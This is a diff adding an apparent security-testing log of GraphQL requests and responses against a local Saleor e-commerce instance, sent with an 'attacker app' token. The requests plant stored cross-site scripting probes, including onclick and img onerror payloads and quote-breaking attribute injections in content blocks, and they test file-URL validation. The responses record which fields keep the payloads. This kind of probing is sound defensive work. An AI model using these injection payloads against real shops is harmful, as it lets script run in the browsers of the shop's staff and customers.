@@ -1,0 +1,143 @@
+
+>>> POST /graphql/ (Authorization: Bearer <attacker app>)
+{
+  "query": "mutation($c:JSONString,$pt:ID!){pageCreate(input:{title:\"M05 L2\",content:$c,pageType:$pt,isPublished:true}){page{id content} errors{field message}}}",
+  "variables": {
+    "c": "{\"blocks\":[{\"id\":\"l2\",\"type\":\"paragraph\",\"data\":{\"text\":\"<b onclick=\\\"console.log('P4')\\\">L2 probe</b>\"}}]}",
+    "pt": "UGFnZVR5cGU6OA=="
+  }
+}
+<<< HTTP 200 (290 ms)
+{"data":{"pageCreate":{"page":{"id":"UGFnZToxNw==","content":"{\"blocks\": [{\"id\": \"l2\", \"type\": \"paragraph\", \"data\": {\"text\": \"<b onclick=\\\"console.log('P4')\\\">L2 probe</b>\"}}]}"},"errors":[]}},"extensions":{"cost":{"requestedQueryCost":0,"maximumAvailable":50000}}}
+
+>>> POST /graphql/ (Authorization: Bearer <attacker app>)
+{
+  "query": "query($id:ID!){page(id:$id){content}}",
+  "variables": {
+    "id": "UGFnZToxNw=="
+  }
+}
+<<< HTTP 200 (30 ms)
+{"data":{"page":{"content":"{\"blocks\": [{\"id\": \"l2\", \"data\": {\"text\": \"<b>L2 probe</b>\"}, \"type\": \"paragraph\"}]}"}},"extensions":{"cost":{"requestedQueryCost":1,"maximumAvailable":50000}}}
+
+>>> POST /graphql/ (Authorization: Bearer <attacker app>)
+{
+  "query": "mutation($c:JSONString,$pt:ID!){pageCreate(input:{title:\"M06 L3L4\",content:$c,pageType:$pt,isPublished:true}){page{id} errors{field message code}}}",
+  "variables": {
+    "c": "{\"blocks\":[{\"id\":\"\\\" data-p4-id=\\\"x\",\"type\":\"paragraph\",\"data\":{\"text\":\"L3 align\",\"alignment\":\"\\\" data-p4-align=\\\"x\"}},{\"id\":\"h\",\"type\":\"header\",\"data\":{\"text\":\"L3 head\",\"level\":2,\"alignment\":\"\\\" data-p4-halign=\\\"x\"}},{\"id\":\"img\",\"type\":\"image\",\"data\":{\"file\":{\"url\":\"http://localhost:8000/media/products/saleor-beanie-1.png\"},\"caption\":\"\\\" data-p4-cap=\\\"x\",\"withBorder\":false,\"stretched\":false,\"withBackground\":false}},{\"id\":\"emb\",\"type\":\"embed\",\"data\":{\"service\":\"\\\" data-p4-svc=\\\"x\",\"source\":\"https://www.youtube.com/watch?v=aaaaaaaaaaa\",\"embed\":\"https://www.youtube.com/embed/aaaaaaaaaaa\",\"width\":580,\"height\":320,\"caption\":\"c\"}},{\"id\":\"hosturl\",\"type\":\"image\",\"data\":{\"file\":{\"url\":\"https://\\\"data-p4-host=\\\"p4host/p.png\"},\"caption\":\"L4 host\",\"withBorder\":false,\"stretched\":false,\"withBackground\":false}},{\"id\":\"pathurl\",\"type\":\"image\",\"data\":{\"file\":{\"url\":\"https://example.com/p4path\\\".png?a='b\"},\"caption\":\"L4 path\",\"withBorder\":false,\"stretched\":false,\"withBackground\":false}}]}",
+    "pt": "UGFnZVR5cGU6OA=="
+  }
+}
+<<< HTTP 200 (44 ms)
+{"data":{"pageCreate":{"page":{"id":"UGFnZToxOA=="},"errors":[]}},"extensions":{"cost":{"requestedQueryCost":0,"maximumAvailable":50000}}}
+
+>>> POST /graphql/ (Authorization: Bearer <attacker app>)
+{
+  "query": "query($id:ID!){page(id:$id){content}}",
+  "variables": {
+    "id": "UGFnZToxOA=="
+  }
+}
+<<< HTTP 200 (24 ms)
+{"data":{"page":{"content":"{\"blocks\": [{\"id\": \"\\\" data-p4-id=\\\"x\", \"data\": {\"text\": \"L3 align\", \"alignment\": \"\\\" data-p4-align=\\\"x\"}, \"type\": \"paragraph\"}, {\"id\": \"h\", \"data\": {\"text\": \"L3 head\", \"level\": 2, \"alignment\": \"\\\" data-p4-halign=\\\"x\"}, \"type\": \"header\"}, {\"id\": \"img\", \"data\": {\"file\": {\"url\": \"http://localhost:8000/media/products/saleor-beanie-1.png\"}, \"caption\": \"\\\" data-p4-cap=\\\"x\", \"stretched\": false, \"withBorder\": false, \"withBackground\": false}, \"type\": \"image\"}, {\"id\": \"emb\", \"data\": {\"embed\": \"https://www.youtube.com/embed/aaaaaaaaaaa\", \"width\": 580, \"height\": 320, \"source\": \"https://www.youtube.com/watch?v=aaaaaaaaaaa\", \"caption\": \"c\", \"service\": \"\\\" data-p4-svc=\\\"x\"}, \"type\": \"embed\"}, {\"id\": \"hosturl\", \"data\": {\"file\": {\"url\": \"https://\\\"data-p4-host=\\\"p4host/p.png\"}, \"caption\": \"L4 host\", \"stretched\": false, \"withBorder\": false, \"withBackground\": false}, \"type\": \"image\"}, {\"id\": \"pathurl\", \"data\": {\"file\": {\"url\": \"https://example.com/p4path%22.png?a='b\"}, \"caption\": \"L4 path\", \"stretched\": false, \"withBorder\": false, \"withBackground\": false}, \"type\": \"image\"}]}"}},"extensions":{"cost":{"requestedQueryCost":1,"maximumAvailable":50000}}}
+
+### M06/M07 stored content
+{"blocks": [{"id": "\" data-p4-id=\"x", "data": {"text": "L3 align", "alignment": "\" data-p4-align=\"x"}, "type": "paragraph"}, {"id": "h", "data": {"text": "L3 head", "level": 2, "alignment": "\" data-p4-halign=\"x"}, "type": "header"}, {"id": "img", "data": {"file": {"url": "http://localhost:8000/media/products/saleor-beanie-1.png"}, "caption": "\" data-p4-cap=\"x", "stretched": false, "withBorder": false, "withBackground": false}, "type": "image"}, {"id": "emb", "data": {"embed": "https://www.youtube.com/embed/aaaaaaaaaaa", "width": 580, "height": 320, "source": "https://www.youtube.com/watch?v=aaaaaaaaaaa", "caption": "c", "service": "\" data-p4-svc=\"x"}, "type": "embed"}, {"id": "hosturl", "data": {"file": {"url": "https://\"data-p4-host=\"p4host/p.png"}, "caption": "L4 host", "stretched": false, "withBorder": false, "withBackground": false}, "type": "image"}, {"id": "pathurl", "data": {"file": {"url": "https://example.com/p4path%22.png?a='b"}, "caption": "L4 path", "stretched": false, "withBorder": false, "withBackground": false}, "type": "image"}]}
+
+>>> POST /graphql/ (Authorization: Bearer <attacker app>)
+{
+  "query": "mutation($id:ID!,$a:ID!,$v:JSONString){productUpdate(id:$id,input:{attributes:[{id:$a,richText:$v}]}){errors{field message}}}",
+  "variables": {
+    "id": "UHJvZHVjdDoxNjU=",
+    "a": "QXR0cmlidXRlOjc0",
+    "v": "{\"blocks\":[{\"id\":\"create\",\"type\":\"paragraph\",\"data\":{\"text\":\"<b onclick=\\\"console.log('P4-create')\\\">rt-create</b>\"}}]}"
+  }
+}
+<<< HTTP 200 (98 ms)
+{"data":{"productUpdate":{"errors":[]}},"extensions":{"cost":{"requestedQueryCost":0,"maximumAvailable":50000}}}
+
+>>> POST /graphql/ (Authorization: Bearer <attacker app>)
+{
+  "query": "mutation($id:ID!,$a:ID!,$v:JSONString){productUpdate(id:$id,input:{attributes:[{id:$a,richText:$v}]}){errors{field message}}}",
+  "variables": {
+    "id": "UHJvZHVjdDoxNjU=",
+    "a": "QXR0cmlidXRlOjc0",
+    "v": "{\"blocks\":[{\"id\":\"update\",\"type\":\"paragraph\",\"data\":{\"text\":\"<b onclick=\\\"console.log('P4-update')\\\">rt-update</b>\"}}]}"
+  }
+}
+<<< HTTP 200 (79 ms)
+{"data":{"productUpdate":{"errors":[]}},"extensions":{"cost":{"requestedQueryCost":0,"maximumAvailable":50000}}}
+
+>>> POST /graphql/ (Authorization: Bearer <attacker app>)
+{
+  "query": "{shop{name}}",
+  "variables": {}
+}
+<<< HTTP 200 (18 ms)
+{"data":{"shop":{"name":"Saleor e-commerce"}},"extensions":{"cost":{"requestedQueryCost":0,"maximumAvailable":50000}}}
+
+>>> POST /graphql/ (Authorization: Bearer <attacker app>)
+{
+  "query": "mutation($id:ID!,$a:ID!,$v:String){productUpdate(id:$id,input:{attributes:[{id:$a,file:$v}]}){errors{field message}}}",
+  "variables": {
+    "id": "UHJvZHVjdDoxNjU=",
+    "a": "QXR0cmlidXRlOjc1",
+    "v": "https://example.invalid/p4host.pdf"
+  }
+}
+<<< HTTP 200 (35 ms)
+{"data":{"productUpdate":{"errors":[{"field":"attributes","message":"The file_url must be the path to the default storage."}]}},"extensions":{"cost":{"requestedQueryCost":0,"maximumAvailable":50000}}}
+
+>>> POST /graphql/ (Authorization: Bearer <attacker app>)
+{
+  "query": "query($id:ID!){product(id:$id){attributes{values{file{url}}}}}",
+  "variables": {
+    "id": "UHJvZHVjdDoxNjU="
+  }
+}
+<<< HTTP 200 (32 ms)
+{"data":{"product":{"attributes":[{"values":[{"file":null}]},{"values":[{"file":null}]},{"values":[{"file":{"url":"http://localhost:8000/media/file_upload/probe.pdf"}}]}]}},"extensions":{"cost":{"requestedQueryCost":3,"maximumAvailable":50000}}}
+
+>>> POST /graphql/ (Authorization: Bearer <attacker app>)
+{
+  "query": "mutation($id:ID!,$a:ID!,$v:String){productUpdate(id:$id,input:{attributes:[{id:$a,file:$v}]}){errors{field message}}}",
+  "variables": {
+    "id": "UHJvZHVjdDoxNjU=",
+    "a": "QXR0cmlidXRlOjc1",
+    "v": "//example.invalid/p4host.pdf"
+  }
+}
+<<< HTTP 200 (33 ms)
+{"data":{"productUpdate":{"errors":[{"field":"attributes","message":"The file_url must be the path to the default storage."}]}},"extensions":{"cost":{"requestedQueryCost":0,"maximumAvailable":50000}}}
+
+>>> POST /graphql/ (Authorization: Bearer <attacker app>)
+{
+  "query": "query($id:ID!){product(id:$id){attributes{values{file{url}}}}}",
+  "variables": {
+    "id": "UHJvZHVjdDoxNjU="
+  }
+}
+<<< HTTP 200 (31 ms)
+{"data":{"product":{"attributes":[{"values":[{"file":null}]},{"values":[{"file":null}]},{"values":[{"file":{"url":"http://localhost:8000/media/file_upload/probe.pdf"}}]}]}},"extensions":{"cost":{"requestedQueryCost":3,"maximumAvailable":50000}}}
+
+>>> POST /graphql/ (Authorization: Bearer <attacker app>)
+{
+  "query": "mutation($id:ID!,$a:ID!,$v:String){productUpdate(id:$id,input:{attributes:[{id:$a,plainText:$v}]}){errors{field message}}}",
+  "variables": {
+    "id": "UHJvZHVjdDoxNjU=",
+    "a": "QXR0cmlidXRlOjcz",
+    "v": "<img src=x onerror=\"console.log('P4-L12')\">"
+  }
+}
+<<< HTTP 200 (72 ms)
+{"data":{"productUpdate":{"errors":[]}},"extensions":{"cost":{"requestedQueryCost":0,"maximumAvailable":50000}}}
+
+>>> POST /graphql/ (Authorization: Bearer <attacker app>)
+{
+  "query": "query($id:ID!){product(id:$id){attributes{values{plainText name}}}}",
+  "variables": {
+    "id": "UHJvZHVjdDoxNjU="
+  }
+}
+<<< HTTP 200 (34 ms)
+{"data":{"product":{"attributes":[{"values":[{"plainText":"<img src=x onerror=\"console.log('P4-L12')\">","name":"<img src=x onerror=\"console.log('P4-L12')\">"}]},{"values":[{"plainText":null,"name":"rt-update"}]},{"values":[{"plainText":null,"name":"probe.pdf"}]}]}},"extensions":{"cost":{"requestedQueryCost":3,"maximumAvailable":50000}}}
